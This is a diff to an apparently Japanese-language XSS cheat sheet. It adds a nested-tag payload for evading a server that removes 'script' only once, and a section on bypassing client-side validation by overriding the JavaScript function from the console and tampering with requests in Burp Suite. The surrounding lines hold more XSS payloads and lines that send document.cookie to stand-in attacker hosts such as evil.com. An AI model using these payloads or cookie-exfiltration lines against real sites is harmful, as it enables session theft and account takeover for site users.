@@ -37,6 +37,10 @@
 <!-- 大文字/小文字 -->
 <ScRiPt>alert(1)</ScRiPt>
 
+<!-- 再帰的削除回避 -->
+<sscriptcript>alert(1)</sscriptcript>
+<!-- サーバーが "script" を1回だけ空文字に置換する場合に有効 -->
+
 <!-- イベントハンドラ -->
 <img src=x onerror=alert(1)>
 <body onload=alert(1)>
@@ -65,6 +69,11 @@ fetch('https://your-server.com/?c='+document.cookie)
 // 短縮版
 <script>location='//evil.com/?'+document.cookie</script>
 ```
+
+## クライアント側ロジックのバイパス (Bypass)
+- **バリデーションの無効化**: ブラウザ側でJavaScriptによる入力チェック（整数チェック等）が行われている場合、コンソールからバリデーション関数を上書きして無効化できる。
+    - `validateForm = () => true;`
+- **サーバー側チェックの欠如**: クライアント側でのみチェックが行われ、サーバー側でサニタイズされていない場合に、上記手法やBurp Suiteでのリクエスト改竄が有効。
 
 ## CSP Bypass
 ```
